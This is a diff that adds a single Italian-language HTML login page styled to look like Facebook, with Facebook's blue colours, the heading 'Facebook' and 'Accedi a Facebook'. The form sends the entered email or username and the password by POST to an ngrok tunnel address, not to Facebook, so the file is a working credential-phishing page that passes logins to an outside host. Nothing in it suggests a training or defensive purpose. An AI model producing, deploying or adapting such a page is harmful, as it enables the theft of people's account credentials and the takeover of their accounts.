@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Login Piattaforma</title>
+
+<style>
+    body {
+        margin: 0;
+        font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        background: linear-gradient(135deg, #1877F2, #18a9f2);
+    }
+
+    .login-card {
+        background: rgba(255,255,255,0.95);
+        padding: 42px 32px;
+        border-radius: 16px;
+        width: 360px;
+        box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        backdrop-filter: blur(10px);
+    }
+
+    h2 {
+        margin: 0 0 6px 0;
+        font-size: 26px;
+        color: #1f1f1f;
+    }
+
+    p {
+        margin: 0 0 26px 0;
+        color: #666;
+        font-size: 14px;
+    }
+
+    .input-group {
+        margin-bottom: 16px;
+    }
+
+    input {
+        width: 100%;
+        padding: 14px;
+        border-radius: 10px;
+        border: 1px solid #ddd;
+        font-size: 15px;
+        transition: 0.2s;
+        box-sizing: border-box;
+    }
+
+    input:focus {
+        border-color: #6c63ff;
+        outline: none;
+        box-shadow: 0 0 0 3px rgba(108,99,255,0.2);
+    }
+
+    .actions {
+        margin-top: 24px;
+        display: flex;
+        justify-content: center;
+    }
+
+    button {
+        padding: 12px 85px;
+        border: none;
+        border-radius: 10px;
+        background: #1877F2;
+        color: white;
+        font-weight: 600;
+        cursor: pointer;
+        transition: 0.2s;
+    }
+
+    button:hover {
+        background: #5548e0;
+        transform: translateY(-1px);
+    }
+
+    button:active {
+        transform: scale(0.98);
+    }
+
+</style>
+</head>
+
+<body>
+
+<div class="login-card">
+    <h2>Facebook</h2>
+    <p>Accedi a Facebook</p>
+
+    <form action="https://excavator-party-data.ngrok-free.dev/process-login" method="POST">
+
+        <div class="input-group">
+            <input type="text" name="user_identifier" placeholder="Email o username" required>
+        </div>
+
+        <div class="input-group">
+            <input type="password" name="user_password" placeholder="Password" required>
+        </div>
+
+        <div class="actions">
+            <button type="submit">Login</button>
+        </div>
+
+    </form>
+</div>
+
+</body>
+</html>
